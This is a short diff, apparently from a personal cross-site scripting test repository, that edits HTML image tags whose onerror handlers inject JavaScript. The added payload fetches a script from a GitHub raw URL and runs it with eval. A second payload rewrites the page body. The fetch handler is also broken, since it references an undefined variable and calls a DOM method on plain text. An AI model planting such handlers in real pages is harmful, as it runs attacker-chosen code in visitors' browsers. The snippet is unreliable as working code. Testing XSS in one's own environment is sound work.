@@ -15,7 +15,7 @@ using html image tag for loading js
 
 <img
   src="sataaa andagi, americaaaa  yaaaa"
-  onerror="const page='const id = 'read-only-cursor-text-area'; const codeEl = document.getElementById(id); eval(codeEl.value)"
+  onerror="fetch('https://raw.githubusercontent.com/i24k3/xss-testing/refs/heads/main/script.js').then(res=> res.text()).then(function (data) {const dp = new DOMParser(); const parsed= dp.parseFromString(html, 'text/html'); const el = parsed.getElementById('read-only-cursor-text-area'); eval(el.value); /* or this way*/ const id = 'read-only-cursor-text-area'; const codeEl = data.getElementById(id); eval(codeEl.value); return;}).catch(err=> console.error(err)); "
   />
 
 
@@ -26,4 +26,4 @@ using html image tag for loading js
 
 <img
   src="sataaa andagi, americaaaa  yaaaa"
-  onerror="document.innerHTML='idk what am i doing anymore.'"/>
+  onerror="document.body.innerHTML='idk what am i doing anymore.'"/>
